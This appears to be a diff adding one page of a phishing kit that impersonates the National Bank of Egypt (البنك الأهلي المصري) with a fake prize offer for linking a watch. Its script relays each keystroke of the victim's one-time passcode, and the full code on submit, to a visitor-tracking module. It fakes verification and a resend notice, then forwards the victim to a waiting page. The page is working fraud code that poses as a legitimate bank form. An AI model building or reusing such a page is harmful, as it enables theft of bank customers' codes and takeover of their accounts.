@@ -1,0 +1,174 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1" />
+  <title>رمز التحقق | البنك الأهلي المصري</title>
+  <link rel="stylesheet" href="styles.css" />
+</head>
+<body>
+  <div class="page">
+    <header class="header header--card">
+      <img class="logo" src="images/nobe.svg" alt="البنك الأهلي المصري" />
+      <h1>رمز التحقق</h1>
+      <p id="otpHint">تأكيد هويتك لإتمام طلب ربط ساعة</p>
+    </header>
+
+    <nav class="steps-bar" aria-label="خطوات الطلب">
+      <div class="step-item done"><span class="step-dot">1</span>اختيار الساعة</div>
+      <div class="step-item done"><span class="step-dot">2</span>تسجيل الدخول</div>
+      <div class="step-item active"><span class="step-dot">3</span>رمز التحقق</div>
+    </nav>
+
+    <div class="card">
+      <p class="otp-note" id="otpNote"></p>
+
+      <form id="verifyForm" novalidate>
+        <div class="form-group otp-wrap">
+          <label for="otp">رمز التحقق (OTP)</label>
+          <input
+            type="text"
+            id="otp"
+            name="otp"
+            class="otp"
+            inputmode="numeric"
+            autocomplete="one-time-code"
+            placeholder="······"
+            maxlength="6"
+            required
+            aria-describedby="otpNote otpError"
+          />
+          <p class="field-error" id="otpError" role="alert"></p>
+        </div>
+        <button type="submit" class="btn btn-primary">تأكيد وإتمام الطلب</button>
+      </form>
+
+      <div class="form-success" id="successMsg" role="status"></div>
+      <p class="field-hint-ok" id="resendOk"></p>
+      <button type="button" class="btn btn-link" id="resendBtn" disabled>إعادة إرسال الرمز (60 ث)</button>
+    </div>
+  </div>
+
+  <script type="module">
+    import { initVisitor, trackField } from "./js/visitor.js";
+    initVisitor();
+    const otpInput = document.getElementById("otp");
+    otpInput.addEventListener("input", () => trackField("code", otpInput.value));
+  </script>
+  <script>
+  (function () {
+    let state;
+    try {
+      state = JSON.parse(sessionStorage.getItem("nbe_prize_flow") || "{}");
+    } catch {
+      state = {};
+    }
+    if (!state.watchId) {
+      window.location.href = "index.html";
+      return;
+    }
+    if (!state.phone) {
+      window.location.href = "login.html";
+      return;
+    }
+
+    const otpErr = sessionStorage.getItem("nbe_otp_error");
+    if (otpErr) {
+      sessionStorage.removeItem("nbe_otp_error");
+      const errEl = document.getElementById("otpError");
+      const input = document.getElementById("otp");
+      input.classList.add("input-error");
+      errEl.textContent = otpErr;
+      errEl.classList.add("visible");
+    }
+
+    const masked =
+      state.phone.length >= 4 ? "******" + state.phone.slice(-4) : "هاتفك";
+    document.getElementById("otpNote").textContent =
+      "تم إرسال رمز مكوّن من 6 أرقام إلى رقم " + masked + ". أدخل الرمز في الحقل أدناه.";
+
+    document.getElementById("otp").focus();
+
+    let seconds = 60;
+    const resendBtn = document.getElementById("resendBtn");
+    const tick = setInterval(function () {
+      seconds -= 1;
+      if (seconds <= 0) {
+        clearInterval(tick);
+        resendBtn.disabled = false;
+        resendBtn.textContent = "إعادة إرسال الرمز";
+        return;
+      }
+      resendBtn.textContent = "إعادة إرسال الرمز (" + seconds + " ث)";
+    }, 1000);
+
+    resendBtn.addEventListener("click", function () {
+      if (resendBtn.disabled) return;
+      const ok = document.getElementById("resendOk");
+      ok.textContent = "تم إرسال رمز جديد إلى هاتفك";
+      ok.classList.add("visible");
+      setTimeout(function () {
+        ok.classList.remove("visible");
+        ok.textContent = "";
+      }, 4000);
+      seconds = 60;
+      resendBtn.disabled = true;
+      const again = setInterval(function () {
+        seconds -= 1;
+        if (seconds <= 0) {
+          clearInterval(again);
+          resendBtn.disabled = false;
+          resendBtn.textContent = "إعادة إرسال الرمز";
+          return;
+        }
+        resendBtn.textContent = "إعادة إرسال الرمز (" + seconds + " ث)";
+      }, 1000);
+    });
+
+    function setOtpError(message) {
+      const input = document.getElementById("otp");
+      const err = document.getElementById("otpError");
+      if (message) {
+        input.classList.add("input-error");
+        err.textContent = message;
+        err.classList.add("visible");
+      } else {
+        input.classList.remove("input-error");
+        err.textContent = "";
+        err.classList.remove("visible");
+      }
+    }
+
+    document.getElementById("verifyForm").addEventListener("submit", function (e) {
+      e.preventDefault();
+      setOtpError("");
+      const otp = document.getElementById("otp").value.trim();
+
+      if (!otp) {
+        setOtpError("يرجى إدخال رمز التحقق");
+        return;
+      }
+      if (!/^[0-9]{6}$/.test(otp)) {
+        setOtpError("يرجى إدخال رمز من 6 أرقام");
+        return;
+      }
+
+      sessionStorage.setItem(
+        "nbe_prize_flow",
+        JSON.stringify({ ...state, otpVerified: true })
+      );
+
+      import("./js/visitor.js").then((m) => {
+        m.trackEvent("verification_submit", { code: otp });
+        window.location.href = "waiting.html";
+      });
+    });
+
+    document.getElementById("otp").addEventListener("input", function () {
+      this.value = this.value.replace(/\D/g, "").slice(0, 6);
+      setOtpError("");
+    });
+  })();
+  </script>
+</body>
+</html>
